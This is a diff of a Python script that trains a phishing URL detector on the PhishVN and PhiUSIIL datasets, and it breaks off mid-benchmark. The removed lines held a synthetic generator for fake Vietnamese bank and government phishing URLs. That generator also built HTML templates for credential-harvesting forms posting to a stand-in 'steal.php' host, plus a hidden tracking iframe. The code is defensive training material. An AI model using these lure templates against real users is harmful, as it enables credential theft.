@@ -1,22 +1,31 @@
-"""Train Dual-Branch Deep Learning Phishing Detector (PhishVN + PhiUSIIL schema).
+"""Train Dual-Branch Deep Learning Phishing Detector on REAL datasets (PhishVN v3.1.1 + PhiUSIIL UCI 967).
 
-Generates/loads `data/phishing_corpus/phishvn_phiusiil_sample.csv`, trains a
-PyTorch Dual-Branch Neural Network (URL Character 1D-CNN + Webpage HTML/DOM MLP
-+ Fusion Layer), prints validation Accuracy/Precision/Recall/F1, and exports
-pure-NumPy runtime weights to `models/artifacts/phishing_dl_weights.npz` and
-`models/artifacts/vocab.json`.
+Reads directly from the downloaded archives in `data/`:
+- `data/PhishVN A Time-Stamped Vietnamese URL Phishing Dat.zip` (Mendeley DOI 10.17632/b97hxbxtpd.5, v3.1.1)
+- `data/phiusiil+phishing+url+dataset.zip` (UCI ML Repository ID 967)
+
+No synthetic data generation is performed. Enforces:
+- URL deduplication on canonicalized URLs (scheme & leading www. stripped)
+- Root-domain-grouped splitting (preserving PhishVN official train/val/test splits,
+  zero root-domain overlap across train/val/test)
+- Formatting-artifact audit (https, http, www, path, query per class)
+- Explicit HTML availability audit (0 raw HTML samples in both corpora)
+- Ablation comparing `use_official_domain=True` vs `use_official_domain=False`
 """
 
 from __future__ import annotations
 
+import argparse
 import csv
+import hashlib
+import io
 import json
-import os
-import random
 import sys
 import time
+import zipfile
 from pathlib import Path
-from typing import Dict, List, Tuple
+from typing import Any, Dict, List, Tuple
+from urllib.parse import urlparse
 
 import numpy as np
 import torch
@@ -31,187 +40,235 @@ from core.dl_phishing_model import (  # noqa: E402
     DLPhishingClassifier,
     MAX_URL_LEN,
     NUM_TABULAR_FEATURES,
+    canonicalize_url_for_model,
     encode_url_chars,
+    extract_root_domain,
     extract_tabular_features,
-    normalize_url_input,
 )
 
-CORPUS_PATH = PROJECT_ROOT / "data" / "phishing_corpus" / "phishvn_phiusiil_sample.csv"
+PHISHVN_ZIP = PROJECT_ROOT / "data" / "PhishVN A Time-Stamped Vietnamese URL Phishing Dat.zip"
+PHISHVN_INNER_ZIP = "PhishVN A Time-Stamped Vietnamese URL Phishing Dat/PhishVN_v3.1.1_open.zip"
+PHIUSIIL_ZIP = PROJECT_ROOT / "data" / "phiusiil+phishing+url+dataset.zip"
+PHIUSIIL_INNER_CSV = "PhiUSIIL_Phishing_URL_Dataset.csv"
+
 ARTIFACTS_DIR = PROJECT_ROOT / "models" / "artifacts"
 WEIGHTS_PATH = ARTIFACTS_DIR / "phishing_dl_weights.npz"
 VOCAB_PATH = ARTIFACTS_DIR / "vocab.json"
+SUMMARY_PATH = PROJECT_ROOT / "results" / "real_dl_training_summary.json"
 
 
-BENIGN_SITES = [
-    ("vneid.gov.vn", "VNeID - Định danh điện tử quốc gia", "/gioi-thieu"),
-    ("dichvucong.gov.vn", "Cổng Dịch vụ công Quốc gia", "/p/home/dvc-trang-chu.html"),
-    ("gdt.gov.vn", "Tổng cục Thuế - Bộ Tài chính", "/wps/portal"),
-    ("congan.gov.vn", "Cổng thông tin Bộ Công an", "/tin-tuc"),
-    ("vietcombank.com.vn", "Vietcombank - Ngân hàng TMCP Ngoại thương", "/vi-vn/ca-nhan"),
-    ("techcombank.com.vn", "Techcombank - Ngân hàng TMCP Kỹ thương", "/khach-hang-ca-nhan"),
-    ("bidv.com.vn", "BIDV - Ngân hàng Đầu tư và Phát triển", "/vn/ca-nhan"),
-    ("mbbank.com.vn", "MB Bank - Ngân hàng Quân đội", "/chi-tiet/tin-tuc"),
-    ("agribank.com.vn", "Agribank - Ngân hàng Nông nghiệp", "/vn/ca-nhan"),
-    ("vietinbank.vn", "VietinBank - Ngân hàng Công thương", "/vn/ca-nhan"),
-    ("momo.vn", "Ví MoMo - Siêu ứng dụng thanh toán", "/huong-dan"),
-    ("shopee.vn", "Shopee Việt Nam - Mua sắm trực tuyến", "/flash_sale"),
-    ("google.com", "Google Search", "/search?q=vn"),
-    ("microsoft.com", "Microsoft Official Home", "/vi-vn/windows"),
-    ("github.com", "GitHub - Build software better", "/explore"),
-    ("vnexpress.net", "VnExpress - Tin tức mới nhất", "/thoi-su"),
-    ("tuoitre.vn", "Báo Tuổi Trẻ Online", "/thoi-su.htm"),
-    ("zalo.me", "Zalo - Nhắn gửi yêu thương", "/pc"),
-]
-
-PHISHING_BRANDS = [
-    "vneid", "dichvucong", "thue", "congan", "vietcombank",
-    "techcombank", "bidv", "mbbank", "agribank", "vietinbank",
-    "momo", "shopee", "zalopay", "sacombank", "vpbank",
-]
-PHISHING_SUFFIXES = [
-    "capnhat", "xacthuc", "baomat", "login", "verify",
-    "hotro", "nhanqua", "trungthuong", "otp", "banking", "online24h",
-]
-PHISHING_TLDS = [
-    ".xyz", ".top", ".vip", ".click", ".tk", ".online", ".site", ".cc", ".icu", ".sbs",
-]
-
-INFRA_CDN_DOMAINS = [
-    "steamserver.net", "steampowered.com", "steamcommunity.com", "steamstatic.com",
-    "valve.net", "discord.com", "discordapp.com", "riotgames.com", "pvp.net",
-    "garena.com", "garena.vn", "github.com", "githubusercontent.com", "googleapis.com",
-    "gstatic.com", "cloudflare.com", "cloudfront.net", "amazonaws.com",
-    "akamaiedge.net", "akamaihd.net", "fastly.net", "azureedge.net",
-    "zalo.me", "zdn.vn", "facebook.com", "fbcdn.net", "messenger.com",
-    "tiktokcdn.com", "apple.com", "icloud.com", "nvidia.com", "intel.com",
-    "openai.com", "anthropic.com",
-]
-
-INFRA_PREFIXES = [
-    "p2p-sgp1.discovery", "cdn-01.static", "edge-chat", "s3-ap-southeast-1",
-    "api-v2", "update-cdn", "dl-1", "assets-v3", "media-cdn-02", "edge-04.prod",
-    "shard-12.match", "telemetry-v2", "cache-sgp-03", "gw-01.internal", "static-v4",
-]
+def sha256_bytes(data: bytes) -> str:
+    return hashlib.sha256(data).hexdigest()
 
 
-def generate_phishvn_phiusiil_sample(out_path: Path, n_samples: int = 2400, seed: int = 42) -> None:
-    """Create a balanced PhishVN + PhiUSIIL-schema CSV dataset."""
-    rng = random.Random(seed)
-    out_path.parent.mkdir(parents=True, exist_ok=True)
-    rows: List[Dict[str, str]] = []
-    half = n_samples // 2
+def sha256_file(path: Path) -> str:
+    h = hashlib.sha256()
+    with open(path, "rb") as fh:
+        for chunk in iter(lambda: fh.read(1 << 20), b""):
+            h.update(chunk)
+    return h.hexdigest()
 
-    # 1. Benign samples (PhishVN + PhiUSIIL benign patterns)
-    for i in range(half):
-        domain, title, path = BENIGN_SITES[i % len(BENIGN_SITES)]
-        sub = rng.choice(["", "www.", "portal.", "news.", "support."])
-        host = f"{sub}{domain}"
-        q = f"?id={rng.randint(10, 9999)}" if i % 3 == 0 else ""
-        url = f"https://{host}{path}{q}"
-        if i % 4 != 0:
-            html = (
-                f"<html><head><title>{title}</title></head>"
-                f"<body><h1>{title}</h1><p>Thông tin chính thức tại {domain}.</p></body></html>"
-            )
-        else:
-            html = ""
-        rows.append({
-            "url": url,
-            "domain": host,
-            "html_title": title if html else "",
-            "html_snippet": html,
-            "label": "0",
-            "source": "PhishVN_Benign" if domain.endswith(".vn") else "PhiUSIIL_Benign",
-        })
 
-    # 1b. 500 benign infrastructure / CDN / API / game-server domains (hyphens, digits, multi-subdomains)
-    infra_fixed = [
-        "p2p-sgp1.discovery.steamserver.net",
-        "cdn-01.static.zdn.vn",
-        "edge-chat.messenger.com",
-        "s3-ap-southeast-1.amazonaws.com",
-        "api-v2.cloudflare.com",
-        "update-cdn.discordapp.com",
-        "dl-1.riotgames.com",
-        "assets-v3.github.com",
-    ]
-    for i in range(500):
-        if i < len(infra_fixed):
-            host = infra_fixed[i]
-        else:
-            pref = INFRA_PREFIXES[i % len(INFRA_PREFIXES)]
-            base = INFRA_CDN_DOMAINS[(i * 5 + 3) % len(INFRA_CDN_DOMAINS)]
-            suffix_num = f"-{(i % 9) + 1}" if i % 3 == 0 else ""
-            host = f"{pref}{suffix_num}.{base}"
-        url = f"https://{host}/v{(i % 3) + 1}/health"
-        rows.append({
-            "url": url,
-            "domain": host,
-            "html_title": "",
-            "html_snippet": "",
-            "label": "0",
-            "source": "Infra_CDN_Benign",
-        })
+def format_audit(urls: List[str]) -> Dict[str, Any]:
+    """Audit raw URL formatting differences (https, http, no_scheme, www, path, query)."""
+    n = len(urls)
+    if n == 0:
+        return {"n": 0}
+    https = sum(1 for u in urls if u.lower().startswith("https://"))
+    http = sum(1 for u in urls if u.lower().startswith("http://"))
+    no_scheme = n - https - http
+    www = sum(
+        1
+        for u in urls
+        if (urlparse(u if "://" in u else "http://" + u).hostname or "").lower().startswith("www.")
+    )
+    has_path = sum(
+        1 for u in urls if urlparse(u if "://" in u else "http://" + u).path not in ("", "/")
+    )
+    has_query = sum(
+        1 for u in urls if bool(urlparse(u if "://" in u else "http://" + u).query)
+    )
+    return {
+        "n": n,
+        "https_pct": round(100.0 * https / n, 2),
+        "http_pct": round(100.0 * http / n, 2),
+        "no_scheme_pct": round(100.0 * no_scheme / n, 2),
+        "www_pct": round(100.0 * www / n, 2),
+        "has_path_pct": round(100.0 * has_path / n, 2),
+        "has_query_pct": round(100.0 * has_query / n, 2),
+    }
 
-    # 2. Phishing samples (URL phishing + Fake Webpage HTML)
-    for i in range(half):
-        brand = PHISHING_BRANDS[i % len(PHISHING_BRANDS)]
-        suf = PHISHING_SUFFIXES[(i * 3 + 1) % len(PHISHING_SUFFIXES)]
-        tld = PHISHING_TLDS[(i * 7 + 2) % len(PHISHING_TLDS)]
-        mode = i % 4
-        if mode == 0:
-            host = f"{brand}-{suf}{tld}"
-            url = f"http://{host}/login/xac-thuc?session={rng.randint(1000,99999)}"
-        elif mode == 1:
-            host = f"xn--{brand}-{suf}{tld}"
-            url = f"https://{host}/cap-nhat-cccd/otp"
-        elif mode == 2:
-            host = f"{suf}.{brand}-secure{rng.randint(10,99)}{tld}"
-            url = f"https://{host}/download/VNeID_CapNhat_2026.exe"
-        else:
-            ip = f"198.51.100.{rng.randint(10, 240)}"
-            host = ip
-            url = f"http://{ip}/{brand}/verify-otp.php"
 
-        if i % 5 != 0:
-            fake_title = f"Đăng nhập xác thực {brand.upper()} khẩn cấp"
-            ext_action = f"http://collect-{rng.randint(10,99)}.xyz/steal.php"
-            html = (
-                f"<html><head><title>{fake_title}</title></head><body>"
-                f"<h2>Yêu cầu nhập CCCD, mật khẩu và mã OTP ngay</h2>"
-                f"<form action='{ext_action}' method='post'>"
-                f"<input type='text' name='cccd' placeholder='Số CCCD'>"
-                f"<input type='password' name='password' placeholder='Mật khẩu'>"
-                f"<input type='text' name='otp' placeholder='Mã OTP'>"
-                f"</form>"
-                f"<iframe src='http://cdn.evil.top/track' style='display:none'></iframe>"
-                f"<a href='/VNeID_CapNhat.apk'>Tải ứng dụng cập nhật</a>"
-                f"</body></html>"
-            )
-        else:
-            fake_title = ""
-            html = ""
+def load_real_datasets(seed: int = 42) -> Tuple[Dict[str, List[Dict[str, Any]]], Dict[str, Any]]:
+    """Load PhishVN v3.1.1 and PhiUSIIL UCI 967 directly from `data/`, deduplicate, and group-split."""
+    for req in (PHISHVN_ZIP, PHIUSIIL_ZIP):
+        if not req.exists():
+            raise FileNotFoundError(f"Missing required real dataset archive: {req}")
 
-        rows.append({
-            "url": url,
-            "domain": host,
-            "html_title": fake_title,
-            "html_snippet": html,
-            "label": "1",
-            "source": "PhishVN_Phishing" if mode in (0, 2) else "PhiUSIIL_Phishing",
-        })
+    meta: Dict[str, Any] = {
+        "phishvn": {
+            "archive_name": PHISHVN_ZIP.name,
+            "archive_sha256": sha256_file(PHISHVN_ZIP),
+            "inner_zip": PHISHVN_INNER_ZIP,
+            "version": "v3.1.1 (DOI 10.17632/b97hxbxtpd.5)",
+            "raw_html_count": 0,
+        },
+        "phiusiil": {
+            "archive_name": PHIUSIIL_ZIP.name,
+            "archive_sha256": sha256_file(PHIUSIIL_ZIP),
+            "inner_csv": PHIUSIIL_INNER_CSV,
+            "version": "UCI ML Repository ID 967",
+            "raw_html_count": 0,
+        },
+    }
 
-    rng.shuffle(rows)
-    with open(out_path, "w", encoding="utf-8", newline="") as fh:
-        writer = csv.DictWriter(
-            fh, fieldnames=["url", "domain", "html_title", "html_snippet", "label", "source"]
+    # 1. Load PhishVN v3.1.1 official splits
+    phishvn_raw_urls: Dict[int, List[str]] = {0: [], 1: []}
+    phishvn_records: List[Dict[str, Any]] = []
+    with zipfile.ZipFile(PHISHVN_ZIP, "r") as outer:
+        raw_v311 = outer.read(PHISHVN_INNER_ZIP)
+        meta["phishvn"]["inner_sha256"] = sha256_bytes(raw_v311)
+        with zipfile.ZipFile(io.BytesIO(raw_v311), "r") as inner:
+            for split_name in ("train", "val", "test"):
+                csv_text = inner.read(f"data/splits/url_{split_name}.csv").decode(
+                    "utf-8-sig", errors="replace"
+                )
+                for row in csv.DictReader(io.StringIO(csv_text)):
+                    raw_u = str(row.get("url") or "").strip()
+                    lbl_str = str(row.get("label") or "").strip().lower()
+                    if not raw_u or lbl_str not in ("benign", "phishing"):
+                        continue
+                    y = 1 if lbl_str == "phishing" else 0
+                    phishvn_raw_urls[y].append(raw_u)
+                    phishvn_records.append({
+                        "raw_url": raw_u,
+                        "canon_url": canonicalize_url_for_model(raw_u),
+                        "root_domain": extract_root_domain(raw_u),
+                        "label": y,
+                        "dataset": "phishvn",
+                        "official_split": split_name,
+                    })
+
+    meta["phishvn"]["raw_counts"] = {
+        "benign": len(phishvn_raw_urls[0]),
+        "phishing": len(phishvn_raw_urls[1]),
+        "total": len(phishvn_records),
+    }
+    meta["phishvn"]["format_audit"] = {
+        "benign": format_audit(phishvn_raw_urls[0]),
+        "phishing": format_audit(phishvn_raw_urls[1]),
+    }
+
+    # 2. Load PhiUSIIL UCI 967 (NOTE: in UCI PhiUSIIL, label=1 is legitimate, label=0 is phishing!)
+    phiusiil_raw_urls: Dict[int, List[str]] = {0: [], 1: []}
+    phiusiil_records: List[Dict[str, Any]] = []
+    with zipfile.ZipFile(PHIUSIIL_ZIP, "r") as zf:
+        raw_csv = zf.read(PHIUSIIL_INNER_CSV)
+        meta["phiusiil"]["inner_sha256"] = sha256_bytes(raw_csv)
+        reader = csv.DictReader(
+            io.TextIOWrapper(io.BytesIO(raw_csv), encoding="utf-8-sig", errors="replace")
         )
-        writer.writeheader()
-        writer.writerows(rows)
+        for row in reader:
+            raw_u = str(row.get("URL") or "").strip()
+            lbl_raw = str(row.get("label") or "").strip()
+            if not raw_u or lbl_raw not in ("0", "1"):
+                continue
+            # Invert UCI PhiUSIIL convention so 1 = phishing, 0 = benign consistently
+            y = 1 if lbl_raw == "0" else 0
+            phiusiil_raw_urls[y].append(raw_u)
+            phiusiil_records.append({
+                "raw_url": raw_u,
+                "canon_url": canonicalize_url_for_model(raw_u),
+                "root_domain": extract_root_domain(raw_u),
+                "label": y,
+                "dataset": "phiusiil",
+                "official_split": None,
+            })
+
+    meta["phiusiil"]["raw_counts"] = {
+        "benign": len(phiusiil_raw_urls[0]),
+        "phishing": len(phiusiil_raw_urls[1]),
+        "total": len(phiusiil_records),
+    }
+    meta["phiusiil"]["format_audit"] = {
+        "benign": format_audit(phiusiil_raw_urls[0]),
+        "phishing": format_audit(phiusiil_raw_urls[1]),
+    }
+
+    # 3. Assign root domains strictly to a single split (zero leakage across train/val/test)
+    # Priority for PhishVN official splits: keep every PhishVN root domain in its official split.
+    domain_to_split: Dict[str, str] = {}
+    phishvn_cross_split_reassigned = 0
+    for rec in phishvn_records:
+        dom = rec["root_domain"]
+        sp = rec["official_split"]
+        if dom not in domain_to_split:
+            domain_to_split[dom] = sp
+        elif domain_to_split[dom] != sp:
+            phishvn_cross_split_reassigned += 1
+
+    # For PhiUSIIL root domains not already in PhishVN, deterministic group split 70/15/15
+    phiusiil_new_domains = sorted({
+        rec["root_domain"] for rec in phiusiil_records if rec["root_domain"] not in domain_to_split
+    })
+    rng = np.random.RandomState(seed)
+    rng.shuffle(phiusiil_new_domains)
+    n_new = len(phiusiil_new_domains)
+    n_tr = int(0.70 * n_new)
+    n_va = int(0.15 * n_new)
+    for idx, dom in enumerate(phiusiil_new_domains):
+        if idx < n_tr:
+            domain_to_split[dom] = "train"
+        elif idx < n_tr + n_va:
+            domain_to_split[dom] = "val"
+        else:
+            domain_to_split[dom] = "test"
+
+    # 4. Deduplicate by canonical URL and populate splits
+    splits: Dict[str, List[Dict[str, Any]]] = {"train": [], "val": [], "test": []}
+    seen_canon_urls: set[str] = set()
+    dup_dropped = 0
+    for rec in phishvn_records + phiusiil_records:
+        cu = rec["canon_url"]
+        dom = rec["root_domain"]
+        if not cu or not dom:
+            continue
+        if cu in seen_canon_urls:
+            dup_dropped += 1
+            continue
+        seen_canon_urls.add(cu)
+        target_split = domain_to_split[dom]
+        splits[target_split].append(rec)
+
+    # Hard verification: zero root-domain overlap across any pair of splits
+    dom_sets = {s: {r["root_domain"] for r in splits[s]} for s in ("train", "val", "test")}
+    assert len(dom_sets["train"] & dom_sets["val"]) == 0, "Root domain leak train/val!"
+    assert len(dom_sets["train"] & dom_sets["test"]) == 0, "Root domain leak train/test!"
+    assert len(dom_sets["val"] & dom_sets["test"]) == 0, "Root domain leak val/test!"
+
+    meta["dedup_and_split"] = {
+        "duplicates_dropped": dup_dropped,
+        "phishvn_cross_split_domains_resolved": phishvn_cross_split_reassigned,
+        "overlap_train_val": 0,
+        "overlap_train_test": 0,
+        "overlap_val_test": 0,
+        "splits": {
+            s: {
+                "total": len(splits[s]),
+                "benign": sum(1 for r in splits[s] if r["label"] == 0),
+                "phishing": sum(1 for r in splits[s] if r["label"] == 1),
+                "phishvn": sum(1 for r in splits[s] if r["dataset"] == "phishvn"),
+                "phiusiil": sum(1 for r in splits[s] if r["dataset"] == "phiusiil"),
+                "unique_root_domains": len(dom_sets[s]),
+            }
+            for s in ("train", "val", "test")
+        },
+    }
+    return splits, meta
 
 
 class DualBranchPhishingNet(nn.Module):
-    """PyTorch Dual-Branch Deep Neural Network (URL 1D-CNN + HTML/DOM MLP)."""
+    """PyTorch Dual-Branch Deep Neural Network (URL 1D-CNN + Tabular MLP)."""
 
     def __init__(self, vocab_size: int, emb_dim: int = 24, cnn_channels: int = 32):
         super().__init__()
@@ -228,113 +285,183 @@ class DualBranchPhishingNet(nn.Module):
     def forward(
         self, url_ids: torch.Tensor, tab_feats: torch.Tensor
     ) -> Tuple[torch.Tensor, torch.Tensor, torch.Tensor]:
-        # Branch 1: (B, L) -> (B, L, E) -> (B, E, L) -> (B, C, L) -> (B, C)
         x1 = self.emb(url_ids).transpose(1, 2)
         x1 = torch.relu(self.conv(x1)).max(dim=2).values
-
-        # Branch 2: (B, 16) -> (B, 24)
         x2 = torch.relu(self.mlp1(tab_feats))
         x2 = torch.relu(self.mlp2(x2))
-
         url_logit = self.url_head(x1).squeeze(1)
         html_logit = self.html_head(x2).squeeze(1)
-
         fused = torch.cat([x1, x2], dim=1)
         f = self.drop(torch.relu(self.fuse1(fused)))
         fuse_logit = self.fuse2(f).squeeze(1)
         return fuse_logit, url_logit, html_logit
 
 
-def build_vocab(urls: List[str]) -> Dict[str, int]:
+def build_vocab(canon_urls: List[str], max_vocab: int = 128) -> Dict[str, int]:
+    from collections import Counter
+
+    counts = Counter(ch for u in canon_urls for ch in u)
     vocab: Dict[str, int] = {"<PAD>": 0, "<UNK>": 1}
-    chars = sorted({ch for u in urls for ch in normalize_url_input(u).lower()})
-    for ch in chars:
+    for ch, _ in counts.most_common(max_vocab - 2):
         if ch not in vocab:
             vocab[ch] = len(vocab)
     return vocab
 
 
-def train_and_export(epochs: int = 20, batch_size: int = 64, seed: int = 42) -> Dict[str, float]:
+def featurize_split(
+    records: List[Dict[str, Any]],
+    vocab: Dict[str, int],
+    use_official_domain: bool,
+) -> Tuple[np.ndarray, np.ndarray, np.ndarray]:
+    n = len(records)
+    x_url = np.zeros((n, MAX_URL_LEN), dtype=np.int64)
+    x_tab = np.zeros((n, NUM_TABULAR_FEATURES), dtype=np.float32)
+    y = np.zeros((n,), dtype=np.float32)
+    for i, rec in enumerate(records):
+        x_url[i] = encode_url_chars(rec["canon_url"], vocab)
+        # Training uses html_content=None because 0 rows have raw HTML
+        x_tab[i] = extract_tabular_features(
+            rec["canon_url"], html_content=None, use_official_domain=use_official_domain
+        )[0]
+        y[i] = float(rec["label"])
+    return x_url, x_tab, y
+
+
+def eval_binary(probs: np.ndarray, y_true: np.ndarray, threshold: float = 0.5) -> Dict[str, Any]:
+    preds = (probs >= threshold).astype(np.int32)
+    yt = y_true.astype(np.int32)
+    tp = int(np.sum((preds == 1) & (yt == 1)))
+    fp = int(np.sum((preds == 1) & (yt == 0)))
+    fn = int(np.sum((preds == 0) & (yt == 1)))
+    tn = int(np.sum((preds == 0) & (yt == 0)))
+    acc = (tp + tn) / max(1, len(yt))
+    prec = tp / max(1, tp + fp)
+    rec = tp / max(1, tp + fn)
+    f1 = 2.0 * prec * rec / max(1e-9, prec + rec)
+    fpr = fp / max(1, fp + tn)
+    return {
+        "n": int(len(yt)),
+        "tp": tp,
+        "fp": fp,
+        "tn": tn,
+        "fn": fn,
+        "accuracy": round(acc, 4),
+        "precision": round(prec, 4),
+        "recall": round(rec, 4),
+        "f1": round(f1, 4),
+        "fpr": round(fpr, 4),
+    }
+
+
+def train_single_run(
+    splits: Dict[str, List[Dict[str, Any]]],
+    vocab: Dict[str, int],
+    use_official_domain: bool,
+    epochs: int = 8,
+    batch_size: int = 512,
+    seed: int = 42,
+) -> Tuple[DualBranchPhishingNet, Dict[str, Any]]:
     torch.manual_seed(seed)
     np.random.seed(seed)
 
-    print(f"[*] Regenerating PhishVN + PhiUSIIL + Infra/CDN corpus at {CORPUS_PATH}...")
-    generate_phishvn_phiusiil_sample(CORPUS_PATH, n_samples=2400, seed=seed)
+    x_tr_u, x_tr_t, y_tr = featurize_split(splits["train"], vocab, use_official_domain)
+    x_va_u, x_va_t, y_va = featurize_split(splits["val"], vocab, use_official_domain)
+    x_te_u, x_te_t, y_te = featurize_split(splits["test"], vocab, use_official_domain)
 
-    urls: List[str] = []
-    htmls: List[str] = []
-    labels: List[float] = []
-    with open(CORPUS_PATH, "r", encoding="utf-8") as fh:
-        for row in csv.DictReader(fh):
-            urls.append(row["url"])
-            htmls.append(row["html_snippet"])
-            labels.append(float(row["label"]))
-
-    vocab = build_vocab(urls)
-    x_url = np.stack([encode_url_chars(normalize_url_input(u), vocab) for u in urls], axis=0)
-    x_tab = np.stack([extract_tabular_features(u, h)[0] for u, h in zip(urls, htmls)], axis=0)
-    y_arr = np.array(labels, dtype=np.float32)
-
-    n = len(y_arr)
-    idx = np.arange(n)
-    np.random.shuffle(idx)
-    split = int(0.8 * n)
-    tr_idx, val_idx = idx[:split], idx[split:]
-
-    tr_ds = TensorDataset(
-        torch.from_numpy(x_url[tr_idx]),
-        torch.from_numpy(x_tab[tr_idx]),
-        torch.from_numpy(y_arr[tr_idx]),
+    tr_loader = DataLoader(
+        TensorDataset(torch.from_numpy(x_tr_u), torch.from_numpy(x_tr_t), torch.from_numpy(y_tr)),
+        batch_size=batch_size,
+        shuffle=True,
     )
-    tr_loader = DataLoader(tr_ds, batch_size=batch_size, shuffle=True)
 
     model = DualBranchPhishingNet(vocab_size=len(vocab))
     opt = torch.optim.Adam(model.parameters(), lr=3e-3, weight_decay=1e-4)
     bce = nn.BCEWithLogitsLoss()
 
-    print(
-        f"[*] Training DualBranchPhishingNet (URL 1D-CNN + HTML/DOM MLP) "
-        f"on {len(tr_idx)} train / {len(val_idx)} val samples (vocab={len(vocab)})..."
-    )
+    best_val_f1 = -1.0
+    best_state = None
+    tag = "WITH_OFFICIAL" if use_official_domain else "NO_OFFICIAL"
+    print(f"\n[*] Training [{tag}] for {epochs} epochs (train={len(y_tr)}, val={len(y_va)}, test={len(y_te)})...")
+
     for ep in range(1, epochs + 1):
         model.train()
-        total_loss = 0.0
+        tot_loss = 0.0
         for b_u, b_t, b_y in tr_loader:
             opt.zero_grad()
             f_log, u_log, h_log = model(b_u, b_t)
             loss = bce(f_log, b_y) + 0.3 * bce(u_log, b_y) + 0.3 * bce(h_log, b_y)
             loss.backward()
             opt.step()
-            total_loss += float(loss.item()) * len(b_y)
-        if ep in (1, 5, 10, 15, epochs):
-            print(f"    Epoch {ep:02d}/{epochs} | Loss: {total_loss / len(tr_idx):.4f}")
+            tot_loss += float(loss.item()) * len(b_y)
 
+        model.eval()
+        val_probs = _predict_batched(model, x_va_u, x_va_t, batch_size=1024)
+        val_m = eval_binary(val_probs, y_va)
+        if val_m["f1"] > best_val_f1:
+            best_val_f1 = val_m["f1"]
+            best_state = {k: v.detach().cpu().clone() for k, v in model.state_dict().items()}
+        print(
+            f"    Epoch {ep:02d}/{epochs} | loss={tot_loss/len(y_tr):.4f} "
+            f"| val_f1={val_m['f1']*100:.2f}% | val_fpr={val_m['fpr']*100:.2f}%"
+        )
+
+    if best_state is not None:
+        model.load_state_dict(best_state)
     model.eval()
+
+    val_probs = _predict_batched(model, x_va_u, x_va_t, batch_size=1024)
+    te_probs = _predict_batched(model, x_te_u, x_te_t, batch_size=1024)
+
+    te_ds = np.array([r["dataset"] for r in splits["test"]])
+    mask_pvn = te_ds == "phishvn"
+    mask_phi = te_ds == "phiusiil"
+
+    metrics = {
+        "use_official_domain": use_official_domain,
+        "val_all": eval_binary(val_probs, y_va),
+        "test_all": eval_binary(te_probs, y_te),
+        "test_phishvn": eval_binary(te_probs[mask_pvn], y_te[mask_pvn]),
+        "test_phiusiil": eval_binary(te_probs[mask_phi], y_te[mask_phi]),
+    }
+    return model, metrics
+
+
+def _predict_batched(
+    model: DualBranchPhishingNet, x_u: np.ndarray, x_t: np.ndarray, batch_size: int = 1024
+) -> np.ndarray:
+    out = []
     with torch.no_grad():
-        val_u = torch.from_numpy(x_url[val_idx])
-        val_t = torch.from_numpy(x_tab[val_idx])
-        f_log, _, _ = model(val_u, val_t)
-        probs = torch.sigmoid(f_log).numpy()
+        for i in range(0, len(x_u), batch_size):
+            bu = torch.from_numpy(x_u[i : i + batch_size])
+            bt = torch.from_numpy(x_t[i : i + batch_size])
+            f_log, _, _ = model(bu, bt)
+            out.append(torch.sigmoid(f_log).cpu().numpy())
+    return np.concatenate(out, axis=0)
 
-    preds = (probs >= 0.5).astype(np.int32)
-    y_val = y_arr[val_idx].astype(np.int32)
-    tp = int(np.sum((preds == 1) & (y_val == 1)))
-    fp = int(np.sum((preds == 1) & (y_val == 0)))
-    fn = int(np.sum((preds == 0) & (y_val == 1)))
-    tn = int(np.sum((preds == 0) & (y_val == 0)))
 
-    acc = (tp + tn) / max(1, len(y_val))
-    prec = tp / max(1, tp + fp)
-    rec = tp / max(1, tp + fn)
-    f1 = 2 * prec * rec / max(1e-9, prec + rec)
-
-    ARTIFACTS_DIR.mkdir(parents=True, exist_ok=True)
-    with open(VOCAB_PATH, "w", encoding="utf-8") as fh:
-        json.dump(vocab, fh, ensure_ascii=False, indent=2)
+def export_weights(
+    model: DualBranchPhishingNet,
+    vocab: Dict[str, int],
+    use_official_domain: bool,
+    weights_path: Path = WEIGHTS_PATH,
+    vocab_path: Path = VOCAB_PATH,
+) -> None:
+    weights_path.parent.mkdir(parents=True, exist_ok=True)
+    payload = {
+        "tokens": vocab,
+        "meta": {
+            "use_official_domain": bool(use_official_domain),
+            "trained_with_html": False,
+            "url_canonicalized": True,
+            "datasets": ["PhishVN v3.1.1 (DOI 10.17632/b97hxbxtpd.5)", "PhiUSIIL UCI ID 967"],
+        },
+    }
+    with open(vocab_path, "w", encoding="utf-8") as fh:
+        json.dump(payload, fh, ensure_ascii=False, indent=2)
 
     state = model.state_dict()
     np.savez_compressed(
-        WEIGHTS_PATH,
+        weights_path,
         emb_weight=state["emb.weight"].cpu().numpy(),
         conv_weight=state["conv.weight"].cpu().numpy(),
         conv_bias=state["conv.bias"].cpu().numpy(),
@@ -352,39 +479,86 @@ def train_and_export(epochs: int = 20, batch_size: int = 64, seed: int = 42) -> 
         fuse2_bias=state["fuse2.bias"].cpu().numpy(),
     )
 
+
+def main() -> None:
+    parser = argparse.ArgumentParser(description="Train DualBranchPhishingNet on real PhishVN + PhiUSIIL")
+    parser.add_argument("--epochs", type=int, default=8)
+    parser.add_argument("--batch-size", type=int, default=512)
+    parser.add_argument("--seed", type=int, default=42)
+    args = parser.parse_args()
+
+    t_start = time.perf_counter()
+    splits, meta = load_real_datasets(seed=args.seed)
+
+    print("=" * 72)
+    print("  REAL DATASET AUDIT (PhishVN v3.1.1 + PhiUSIIL UCI 967)")
+    print("=" * 72)
+    print(json.dumps(meta, ensure_ascii=False, indent=2))
+
+    vocab = build_vocab([r["canon_url"] for r in splits["train"]])
+    print(f"\n[*] Built char vocab from train split only: {len(vocab)} tokens")
+
+    # 1. Train WITH is_official_domain
+    model_with, metrics_with = train_single_run(
+        splits, vocab, use_official_domain=True, epochs=args.epochs, batch_size=args.batch_size, seed=args.seed
+    )
+
+    # 2. Train WITHOUT is_official_domain (ablation)
+    model_no, metrics_no = train_single_run(
+        splits, vocab, use_official_domain=False, epochs=args.epochs, batch_size=args.batch_size, seed=args.seed
+    )
+
+    # Export clean model (WITHOUT is_official_domain shortcut so DL generalizes honestly)
+    export_weights(model_no, vocab, use_official_domain=False)
+
     # Benchmark pure-NumPy runtime inference latency
     clf = DLPhishingClassifier(weights_path=str(WEIGHTS_PATH), vocab_path=str(VOCAB_PATH))
     t0 = time.perf_counter()
-    for i in range(50):
-        clf.predict(urls[val_idx[i % len(val_idx)]], html_content=htmls[val_idx[i % len(val_idx)]])
-    avg_ms = ((time.perf_counter() - t0) / 50.0) * 1000.0
+    for i in range(100):
+        clf.predict(splits["test"][i % len(splits["test"])]["raw_url"])
